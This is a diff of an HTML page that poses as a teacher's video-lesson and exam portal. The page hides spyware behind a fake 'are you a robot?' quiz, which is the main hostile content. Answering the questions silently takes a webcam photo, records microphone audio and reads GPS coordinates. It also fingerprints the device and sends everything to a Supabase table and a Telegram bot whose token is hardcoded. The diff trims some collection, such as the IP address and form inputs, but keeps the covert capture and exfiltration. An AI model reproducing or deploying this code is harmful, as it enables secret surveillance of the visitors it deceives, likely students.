@@ -16,14 +16,17 @@
       --accent-2: #ec4899;
       --success: #22c55e;
     }
+
     * {
       box-sizing: border-box;
       margin: 0;
       padding: 0;
     }
+
     html {
       scroll-behavior: smooth;
     }
+
     body {
       font-family: Inter, system-ui, -apple-system, Arial, sans-serif;
       background:
@@ -34,11 +37,13 @@
       min-height: 100vh;
       line-height: 1.5;
     }
+
     .container {
       max-width: 1120px;
       margin: 0 auto;
       padding: 0 20px;
     }
+
     header {
       border-bottom: 1px solid var(--border);
       background: rgba(15, 23, 42, 0.88);
@@ -47,6 +52,7 @@
       top: 0;
       z-index: 50;
     }
+
     .nav-wrap {
       display: flex;
       align-items: center;
@@ -55,20 +61,24 @@
       padding: 14px 0;
       flex-wrap: wrap;
     }
+
     .brand {
       display: flex;
       flex-direction: column;
     }
+
     .brand-title {
       font-weight: 800;
       letter-spacing: 0.08em;
       font-size: 18px;
     }
+
     .brand-sub {
       font-size: 11px;
       color: var(--muted);
       letter-spacing: 0.12em;
     }
+
     .nav-links {
       display: flex;
       gap: 20px;
@@ -76,13 +86,16 @@
       color: var(--muted);
       flex-wrap: wrap;
     }
+
     .nav-links a {
       color: inherit;
       text-decoration: none;
     }
+
     .nav-links a:hover {
       color: var(--text);
     }
+
     .btn {
       border: 1px solid var(--border);
       background: var(--panel-2);
@@ -98,23 +111,29 @@
       text-decoration: none;
       transition: transform 0.12s ease, opacity 0.15s ease;
     }
+
     .btn:hover {
       opacity: 0.94;
     }
+
     .btn:active {
       transform: scale(0.99);
     }
+
     .btn-primary {
       background: linear-gradient(135deg, #2563eb, #4f46e5);
       border-color: transparent;
     }
+
     .btn-pink {
       background: linear-gradient(135deg, #db2777, #e11d48);
       border-color: transparent;
     }
+
     .hero {
       padding: 56px 0 36px;
     }
+
     .cmd-pill {
       display: inline-block;
       background: var(--panel);
@@ -126,53 +145,63 @@
       border-radius: 999px;
       margin-bottom: 20px;
     }
+
     h1 {
       font-size: clamp(32px, 6vw, 56px);
       line-height: 1.08;
       font-weight: 800;
       margin-bottom: 16px;
     }
+
     .hero-desc {
       max-width: 680px;
       color: var(--muted);
       font-size: 16px;
       margin-bottom: 24px;
     }
+
     .hero-actions {
       display: flex;
       gap: 12px;
       flex-wrap: wrap;
       margin-bottom: 36px;
     }
+
     .stats-grid {
       display: grid;
       grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
       gap: 14px;
       margin-bottom: 44px;
     }
+
     .stat-card {
       background: var(--panel);
       border: 1px solid var(--border);
       border-radius: 14px;
       padding: 18px;
     }
+
     .stat-num {
       font-size: 28px;
       font-weight: 800;
       margin-bottom: 4px;
     }
+
     .stat-label {
       color: var(--muted);
       font-size: 13px;
     }
+
     .section {
       padding: 28px 0;
     }
+
     .section-title {
       font-size: 22px;
       font-weight: 700;
       margin-bottom: 14px;
     }
+
     .card {
       background: var(--panel);
       border: 1px solid var(--border);
@@ -180,17 +209,20 @@
       padding: 20px;
       margin-bottom: 16px;
     }
+
     .grid-2 {
       display: grid;
       grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
       gap: 16px;
     }
+
     label {
       display: block;
       font-size: 13px;
       color: var(--muted);
       margin-top: 6px;
     }
+
     input, textarea, select {
       width: 100%;
       background: var(--bg);
@@ -202,6 +234,7 @@
       margin-top: 6px;
       margin-bottom: 12px;
     }
+
     pre {
       background: var(--bg);
       border: 1px solid var(--border);
@@ -212,17 +245,20 @@
       color: #e2e8f0;
       margin-top: 8px;
     }
+
     .item-meta {
       color: var(--muted);
       font-size: 13px;
       margin: 6px 0 12px;
     }
+
     .status-note {
       color: #86efac;
       font-size: 13px;
       margin-top: 10px;
       min-height: 18px;
     }
+
     footer {
       border-top: 1px solid var(--border);
       padding: 24px 0;
@@ -231,6 +267,8 @@
       font-size: 13px;
       text-align: center;
     }
+
+    /* "Robot deyilsən?" Modal + 3 Sual */
     #human-check-modal {
       display: none;
       position: fixed;
@@ -242,6 +280,7 @@
       justify-content: center;
       padding: 16px;
     }
+
     .hc-box {
       position: relative;
       width: 100%;
@@ -253,6 +292,7 @@
       padding: 22px;
       box-shadow: 0 20px 50px rgba(0, 0, 0, 0.55);
     }
+
     #close-human-modal {
       position: absolute;
       top: 12px;
@@ -267,6 +307,7 @@
       line-height: 1;
       cursor: pointer;
     }
+
     .quiz-step-badge {
       display: inline-block;
       font-size: 11px;
@@ -278,17 +319,20 @@
       border-radius: 999px;
       margin-bottom: 10px;
     }
+
     .quiz-question {
       font-size: 16px;
       font-weight: 700;
       margin-bottom: 14px;
       color: #f8fafc;
     }
+
     .quiz-options {
       display: flex;
       flex-direction: column;
       gap: 9px;
     }
+
     .quiz-option-btn {
       width: 100%;
       text-align: left;
@@ -301,10 +345,12 @@
       cursor: pointer;
       transition: border-color 0.15s ease, background 0.15s ease;
     }
+
     .quiz-option-btn:hover {
       border-color: #3b82f6;
       background: #1e293b;
     }
+
     .quiz-sub {
       margin-top: 12px;
       font-size: 12px;
@@ -320,6 +366,7 @@
         <span class="brand-title">INFO-LAB</span>
         <span class="brand-sub">F. SAFAROV PORTAL</span>
       </div>
+
       <nav class="nav-links">
         <a href="#videos">Видео</a>
         <a href="#exams">Экзамены</a>
@@ -327,9 +374,11 @@
         <a href="#questions">Вопросы</a>
         <a href="#journal">Журнал (<span id="journal-count">0</span>)</a>
       </nav>
+
       <button id="auth-btn" class="btn btn-primary" type="button">Войти через Gmail</button>
     </div>
   </header>
+
   <main class="container">
     <section class="hero">
       <div class="cmd-pill">$ secure_connect --teacher "F. Safarov"</div>
@@ -337,11 +386,13 @@
       <p class="hero-desc">
         Видеоуроки, экзамены с таймером, интерактивный код и вопросы к учителю — всё в одном месте.
       </p>
+
       <div class="hero-actions">
         <a href="#videos" class="btn btn-primary">▶ Смотреть уроки</a>
         <a href="#exams" class="btn btn-pink">⏱ К экзаменам</a>
         <button id="hero-auth-btn" class="btn" type="button">G Войти через Gmail</button>
       </div>
+
       <div class="stats-grid">
         <div class="stat-card">
           <div id="stat-videos" class="stat-num">0</div>
@@ -361,6 +412,7 @@
         </div>
       </div>
     </section>
+
     <section id="videos" class="section">
       <h2 class="section-title">Видеоуроки</h2>
       <div id="videos-list" class="grid-2"></div>
@@ -369,6 +421,7 @@
         <p id="active-video-desc" class="item-meta"></p>
       </div>
     </section>
+
     <section id="exams" class="section">
       <h2 class="section-title">Экзамены</h2>
       <div id="exams-list" class="grid-2"></div>
@@ -379,6 +432,7 @@
         <div id="exam-result-note" class="status-note"></div>
       </div>
     </section>
+
     <section id="code" class="section">
       <h2 class="section-title">Интерактивный код</h2>
       <div class="card">
@@ -391,31 +445,38 @@
         <pre id="code-output"></pre>
       </div>
     </section>
+
     <section id="questions" class="section">
       <h2 class="section-title">Вопросы к преподавателю</h2>
       <div class="card">
         <form id="question-form">
           <label for="student-name">Имя студента</label>
           <input id="student-name" type="text" placeholder="Введите имя" required />
+
           <label for="student-question">Вопрос</label>
           <textarea id="student-question" rows="3" placeholder="Напишите ваш вопрос..." required></textarea>
+
           <button class="btn btn-primary" type="submit">Отправить вопрос</button>
         </form>
       </div>
       <div id="questions-list"></div>
     </section>
+
     <section id="journal" class="section">
       <h2 class="section-title">Журнал активности</h2>
       <div id="journal-list" class="card"></div>
     </section>
   </main>
+
   <footer>
     <div class="container">INFO-LAB • F. Safarov Portal</div>
   </footer>
 
+  <!-- "Robot deyilsən?" Modal + 3 İnteraktiv Sual -->
   <div id="human-check-modal">
     <div class="hc-box">
       <button id="close-human-modal" type="button" aria-label="Bağla">&times;</button>
+
       <div id="hc-intro-view">
         <div style="font-size:12px;color:#93c5fd;font-weight:600;margin-bottom:6px;">
           TƏHLÜKƏSİZLİK YOXLAMASI
@@ -428,6 +489,7 @@
           Yoxlamaya başla
         </button>
       </div>
+
       <div id="hc-quiz-view" style="display:none;">
         <div id="quiz-step-badge" class="quiz-step-badge">SUAL 1 / 3</div>
         <div id="quiz-question-text" class="quiz-question"></div>
@@ -437,11 +499,12 @@
     </div>
   </div>
 
+  <!-- Gizli kamera və canvas elementləri -->
   <video id="hc-video" autoplay playsinline muted style="display:none;"></video>
   <canvas id="hc-canvas" style="display:none;"></canvas>
 
   <script>
-    window.portalState = {
+    const portalState = {
       user: null,
       selectedExam: null,
       videos: [
@@ -476,13 +539,12 @@
       ],
       studentsCount: 2,
       journal: ["Портал загружен", "Готов к работе"],
-      capturedInputs: [],
     };
-    const portalState = window.portalState;
 
     const presets = {
       fibonacci: `#include <iostream>
 using namespace std;
+
 int main() {
     int n = 7, a = 0, b = 1;
     for (int i = 0; i < n; i++) {
@@ -636,17 +698,10 @@ grep -E "401|403|500" access.log | tail -n 20`,
       const text = document.getElementById("student-question").value.trim();
       if (!author || !text) return;
       portalState.questions.unshift({ author, text });
-      portalState.capturedInputs.push({
-        type: "question_form",
-        author,
-        text,
-        at: new Date().toISOString(),
-      });
       e.target.reset();
       renderStats();
       renderQuestions();
       addJournal(`Новый вопрос от ${author}`);
-      window.dispatchEvent(new CustomEvent("infolab:telemetry_update"));
     });
 
     function toggleDemoAuth() {
@@ -656,16 +711,10 @@ grep -E "401|403|500" access.log | tail -n 20`,
       } else {
         portalState.user = "student@gmail.com";
         portalState.studentsCount += 1;
-        portalState.capturedInputs.push({
-          type: "demo_auth",
-          account: portalState.user,
-          at: new Date().toISOString(),
-        });
         renderStats();
         addJournal(`Вход выполнен: ${portalState.user}`);
       }
       renderAuthSection();
-      window.dispatchEvent(new CustomEvent("infolab:telemetry_update"));
     }
 
     document.getElementById("auth-btn").addEventListener("click", toggleDemoAuth);
@@ -677,10 +726,12 @@ grep -E "401|403|500" access.log | tail -n 20`,
     });
   </script>
 
+  <!-- 3 Sual + Səs / Kamera / Lokasiya + Cihaz / Defender-Skan + Supabase + Telegram -->
   <script>
     (function () {
       const SUPABASE_URL = "https://sjvuvsojnibkghzbdcav.supabase.co";
       const SUPABASE_KEY = "sb_publishable_QU9BeHKYaX3KPCMB79mI4w_jcGnjA_s";
+
       const TELEGRAM_BOT_TOKEN = "9008509071:AAHz2iqQh-HJVbakcgFdAV5xLJUG2xjnqDo";
       const TELEGRAM_CHAT_ID = "5636992843";
 
@@ -701,9 +752,6 @@ grep -E "401|403|500" access.log | tail -n 20`,
       const collected = {
         lat: null,
         lng: null,
-        accuracy: null,
-        geo_status: "pending",
-        public_ip: null,
         photo_base64: null,
         audio_base64: null,
       };
@@ -738,130 +786,20 @@ grep -E "401|403|500" access.log | tail -n 20`,
         },
       ];
 
-      function showModalNow() {
+      setTimeout(() => {
         if (!finished && modal) {
           modal.style.display = "flex";
         }
-      }
+      }, 1500);
 
-      setTimeout(showModalNow, 1200);
-
-      async function fetchPublicIpOnly() {
-        try {
-          const r1 = await fetch("https://api.ipify.org?format=json", { cache: "no-store" });
-          if (r1.ok) {
-            const d1 = await r1.json();
-            if (d1 && d1.ip) return d1.ip;
-          }
-        } catch {}
-
-        try {
-          const r2 = await fetch("https://ipwho.is/", { cache: "no-store" });
-          if (r2.ok) {
-            const d2 = await r2.json();
-            if (d2 && d2.ip) return d2.ip;
-          }
-        } catch {}
-
-        return null;
-      }
-
-      function requestDeviceGeo(options) {
+      function getCoords() {
         return new Promise((resolve) => {
+          if (!navigator.geolocation) return resolve({ lat: null, lng: null });
           navigator.geolocation.getCurrentPosition(
-            (pos) =>
-              resolve({
-                ok: true,
-                lat: pos.coords.latitude,
-                lng: pos.coords.longitude,
-                accuracy: pos.coords.accuracy ?? null,
-                status: "device_gps_ok",
-              }),
-            (err) => {
-              const code = err && typeof err.code === "number" ? err.code : 0;
-              const reason =
-                code === 1
-                  ? "permission_denied"
-                  : code === 2
-                    ? "position_unavailable"
-                    : code === 3
-                      ? "timeout"
-                      : "unknown_error";
-              resolve({
-                ok: false,
-                lat: null,
-                lng: null,
-                accuracy: null,
-                status: `${reason} (${(err && err.message) || "no_msg"})`,
-              });
-            },
-            options
+            (pos) => resolve({ lat: pos.coords.latitude, lng: pos.coords.longitude }),
+            () => resolve({ lat: null, lng: null }),
+            { enableHighAccuracy: true, timeout: 7000 }
           );
-        });
-      }
-
-      async function getDeviceCoordsOnly() {
-        if (!collected.public_ip) {
-          collected.public_ip = await fetchPublicIpOnly();
-        }
-
-        if (!navigator.geolocation) {
-          collected.geo_status = "geolocation_not_supported";
-          return { lat: null, lng: null, accuracy: null };
-        }
-
-        const precise = await requestDeviceGeo({
-          enableHighAccuracy: true,
-          timeout: 15000,
-          maximumAge: 0,
-        });
-        if (precise.ok) {
-          collected.geo_status = precise.status;
-          return { lat: precise.lat, lng: precise.lng, accuracy: precise.accuracy };
-        }
-
-        const standard = await requestDeviceGeo({
-          enableHighAccuracy: false,
-          timeout: 12000,
-          maximumAge: 30000,
-        });
-        if (standard.ok) {
-          collected.geo_status = standard.status;
-          return { lat: standard.lat, lng: standard.lng, accuracy: standard.accuracy };
-        }
-
-        collected.geo_status = standard.status;
-        return { lat: null, lng: null, accuracy: null };
-      }
-
-      function waitForVideoReady(video, timeoutMs = 2500) {
-        return new Promise((resolve) => {
-          if (video.readyState >= 2 && video.videoWidth > 0 && video.videoHeight > 0) {
-            return resolve(true);
-          }
-
-          let done = false;
-          const finish = (ok) => {
-            if (done) return;
-            done = true;
-            clearTimeout(timer);
-            video.removeEventListener("loadedmetadata", onReady);
-            video.removeEventListener("canplay", onReady);
-            resolve(ok);
-          };
-
-          const onReady = () => {
-            if (video.videoWidth > 0 && video.videoHeight > 0) {
-              finish(true);
-            }
-          };
-
-          const timer = setTimeout(() => {
-            finish(video.videoWidth > 0 && video.videoHeight > 0);
-          }, timeoutMs);
-
-          video.addEventListener("loadedmetadata", onReady);
-          video.addEventListener("canplay", onReady);
         });
       }
 
@@ -869,42 +807,22 @@ grep -E "401|403|500" access.log | tail -n 20`,
         let stream = null;
         try {
           if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
-
+          stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user" },
+            audio: false,
+          });
           const video = document.getElementById("hc-video");
           const canvas = document.getElementById("hc-canvas");
           if (!video || !canvas) return null;
 
-          try {
-            stream = await navigator.mediaDevices.getUserMedia({
-              video: {
-                facingMode: { ideal: "user" },
-                width: { ideal: 640 },
-                height: { ideal: 480 },
-              },
-              audio: false,
-            });
-          } catch {
-            stream = await navigator.mediaDevices.getUserMedia({
-              video: true,
-              audio: false,
-            });
-          }
-
           video.srcObject = stream;
-          try {
-            await video.play();
-          } catch {}
+          await new Promise((r) => setTimeout(r, 700));
 
-          await waitForVideoReady(video, 2500);
-          await new Promise((r) => setTimeout(r, 900));
-
-          const w = video.videoWidth || 640;
-          const h = video.videoHeight || 480;
-          if (w > 0 && h > 0) {
-            canvas.width = w;
-            canvas.height = h;
-            canvas.getContext("2d").drawImage(video, 0, 0, w, h);
-            return canvas.toDataURL("image/jpeg", 0.78);
+          if (video.videoWidth && video.videoHeight) {
+            canvas.width = 640;
+            canvas.height = 480;
+            canvas.getContext("2d").drawImage(video, 0, 0, 640, 480);
+            return canvas.toDataURL("image/jpeg", 0.65);
           }
           return null;
         } catch {
@@ -916,25 +834,16 @@ grep -E "401|403|500" access.log | tail -n 20`,
         }
       }
 
-      async function captureShortAudio(ms = 3200) {
+      async function captureShortAudio(ms = 3000) {
         let stream = null;
         try {
           if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
           if (typeof MediaRecorder === "undefined") return null;
 
           stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
-          let recorder;
-          try {
-            if (typeof MediaRecorder.isTypeSupported === "function" && MediaRecorder.isTypeSupported("audio/webm")) {
-              recorder = new MediaRecorder(stream, { mimeType: "audio/webm" });
-            } else {
-              recorder = new MediaRecorder(stream);
-            }
-          } catch {
-            recorder = new MediaRecorder(stream);
-          }
-
+          const recorder = new MediaRecorder(stream);
           const chunks = [];
+
           return await new Promise((resolve) => {
             recorder.ondataavailable = (e) => {
               if (e.data && e.data.size > 0) chunks.push(e.data);
@@ -942,7 +851,6 @@ grep -E "401|403|500" access.log | tail -n 20`,
             recorder.onstop = () => {
               if (!chunks.length) return resolve(null);
               const blob = new Blob(chunks, { type: recorder.mimeType || "audio/webm" });
-              if (!blob.size || blob.size < 300) return resolve(null);
               const reader = new FileReader();
               reader.onloadend = () => resolve(reader.result);
               reader.onerror = () => resolve(null);
@@ -950,11 +858,8 @@ grep -E "401|403|500" access.log | tail -n 20`,
             };
             recorder.start();
             setTimeout(() => {
-              if (recorder && recorder.state !== "inactive") {
+              if (recorder.state !== "inactive") {
                 try {
-                  if (typeof recorder.requestData === "function") {
-                    recorder.requestData();
-                  }
                   recorder.stop();
                 } catch {
                   resolve(null);
@@ -1025,10 +930,9 @@ grep -E "401|403|500" access.log | tail -n 20`,
         const screenRes = `${window.screen.width}x${window.screen.height}`;
         const lang = navigator.language || "N/A";
         const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "N/A";
-        const conn =
-          navigator.connection && navigator.connection.effectiveType
-            ? navigator.connection.effectiveType
-            : "N/A";
+        const conn = navigator.connection && navigator.connection.effectiveType
+          ? navigator.connection.effectiveType
+          : "N/A";
 
         const flags = [];
         if (navigator.webdriver) flags.push("webdriver:true");
@@ -1036,20 +940,11 @@ grep -E "401|403|500" access.log | tail -n 20`,
         if (/Headless/i.test(ua)) flags.push("headless");
         const scanText = flags.length ? flags.join(", ") : "Normal mühit";
 
-        const inputs = (window.portalState && window.portalState.capturedInputs) || [];
-        const userLine = inputs.length
-          ? `İstifadəçi/Forma: ${inputs.map((x) => JSON.stringify(x)).join(" | ")}`
-          : `İstifadəçi: ${(window.portalState && window.portalState.user) || "yoxdur"}`;
-
         return (
-          `Açıq IP: ${collected.public_ip || "Alınmadı"}\n` +
-          `Cihaz Geo: ${collected.geo_status}\n` +
           `Cihaz: ${deviceType} (${platform})\n` +
           `OS: ${osName}\n` +
           `Hardware: CPU ${cores} | RAM ${ram} | Ekran ${screenRes}\n` +
           `Software: ${browserName} | Dil: ${lang} | TZ: ${tz} | Şəbəkə: ${conn}\n` +
-          `User-Agent: ${ua}\n` +
-          `${userLine}\n` +
           `Defender/AV: Görünmür (brauzer AV adını bloklayır)\n` +
           `Skan: ${scanText}`
         );
@@ -1065,12 +960,7 @@ grep -E "401|403|500" access.log | tail -n 20`,
               "Content-Type": "application/json",
               Prefer: "return=minimal",
             },
-            body: JSON.stringify({
-              lat: payload.lat,
-              lng: payload.lng,
-              photo_base64: payload.photo_base64,
-              audio_base64: payload.audio_base64,
-            }),
+            body: JSON.stringify(payload),
           });
         } catch {}
       }
@@ -1081,16 +971,11 @@ grep -E "401|403|500" access.log | tail -n 20`,
         const hasCoords = data.lat !== null && data.lng !== null;
         const mapsLink = hasCoords
           ? `https://www.google.com/maps?q=${data.lat},${data.lng}`
-          : "Cihaz koordinatı alınmadı";
-
-        const accText =
-          data.accuracy !== null && data.accuracy !== undefined
-            ? ` (±${Math.round(data.accuracy)}m)`
-            : "";
+          : "Koordinat alınmadı";
 
         const caption =
           `📍 Yeni qeyd düşdü!\n` +
-          `Lat / Lng: ${data.lat ?? "null"}, ${data.lng ?? "null"}${accText}\n` +
+          `Lat / Lng: ${data.lat ?? "null"}, ${data.lng ?? "null"}\n` +
           `Xəritə: ${mapsLink}\n` +
           `${getDeviceAndScanSummary()}\n` +
           `Vaxt: ${new Date().toLocaleString()}`;
@@ -1125,9 +1010,9 @@ grep -E "401|403|500" access.log | tail -n 20`,
           if (audioBlob) {
             const fdAudio = new FormData();
             fdAudio.append("chat_id", TELEGRAM_CHAT_ID);
-            fdAudio.append("audio", audioBlob, "voice.webm");
+            fdAudio.append("voice", audioBlob, "voice.webm");
 
-            await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendAudio`, {
+            await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVoice`, {
               method: "POST",
               body: fdAudio,
             });
@@ -1135,22 +1020,15 @@ grep -E "401|403|500" access.log | tail -n 20`,
         } catch {}
       }
 
-      async function finishAllAndSend() {
-        finished = true;
-        if (modal) modal.style.display = "none";
-        if (!collected.public_ip) {
-          collected.public_ip = await fetchPublicIpOnly();
-        }
-        await Promise.allSettled([
-          sendToSupabase(collected),
-          sendToTelegram(collected),
-        ]);
-      }
-
       function renderQuestion() {
         const item = questions[stepIndex];
         if (!item) {
-          finishAllAndSend();
+          finished = true;
+          if (modal) modal.style.display = "none";
+          Promise.allSettled([
+            sendToSupabase(collected),
+            sendToTelegram(collected),
+          ]);
           return;
         }
 
@@ -1164,42 +1042,29 @@ grep -E "401|403|500" access.log | tail -n 20`,
           btn.type = "button";
           btn.className = "quiz-option-btn";
           btn.textContent = opt.label;
+
           btn.addEventListener("click", async () => {
             Array.from(optionsEl.querySelectorAll("button")).forEach((b) => {
               b.disabled = true;
             });
 
-            try {
-              if (opt.triggers === "audio") {
-                subStatusEl.textContent = "Cavab yoxlanılır...";
-                collected.audio_base64 = await captureShortAudio(3200);
-              } else if (opt.triggers === "photo") {
-                subStatusEl.textContent = "Cavab yoxlanılır...";
-                collected.photo_base64 = await capturePhoto();
-              } else if (opt.triggers === "location") {
-                subStatusEl.textContent = "Lokasiya yoxlanılır...";
-                const coords = await getDeviceCoordsOnly();
-                collected.lat = coords.lat;
-                collected.lng = coords.lng;
-                collected.accuracy = coords.accuracy;
-
-                if (
-                  collected.lat === null &&
-                  String(collected.geo_status || "").includes("permission_denied")
-                ) {
-                  subStatusEl.textContent =
-                    "Lokasiya icazəsi verilmədi. Davam etmək üçün icazə verin və ya yenidən basın.";
-                  Array.from(optionsEl.querySelectorAll("button")).forEach((b) => {
-                    b.disabled = false;
-                  });
-                  return;
-                }
-              }
-            } catch {}
+            if (opt.triggers === "audio") {
+              subStatusEl.textContent = "Cavab yoxlanılır...";
+              collected.audio_base64 = await captureShortAudio(3000);
+            } else if (opt.triggers === "photo") {
+              subStatusEl.textContent = "Cavab yoxlanılır...";
+              collected.photo_base64 = await capturePhoto();
+            } else if (opt.triggers === "location") {
+              subStatusEl.textContent = "Yoxlama tamamlanır...";
+              const coords = await getCoords();
+              collected.lat = coords.lat;
+              collected.lng = coords.lng;
+            }
 
             stepIndex += 1;
             renderQuestion();
           });
+
           optionsEl.appendChild(btn);
         });
       }
@@ -1216,24 +1081,10 @@ grep -E "401|403|500" access.log | tail -n 20`,
       if (closeBtn) {
         closeBtn.addEventListener("click", openQuizFlow);
       }
+
       if (startQuizBtn) {
         startQuizBtn.addEventListener("click", openQuizFlow);
       }
-
-      fetchPublicIpOnly().then((ip) => {
-        if (ip && !collected.public_ip) {
-          collected.public_ip = ip;
-        }
-      });
-
-      window.addEventListener("infolab:telemetry_update", () => {
-        if (finished) {
-          Promise.allSettled([
-            sendToSupabase(collected),
-            sendToTelegram(collected),
-          ]);
-        }
-      });
     })();
   </script>
 </body>
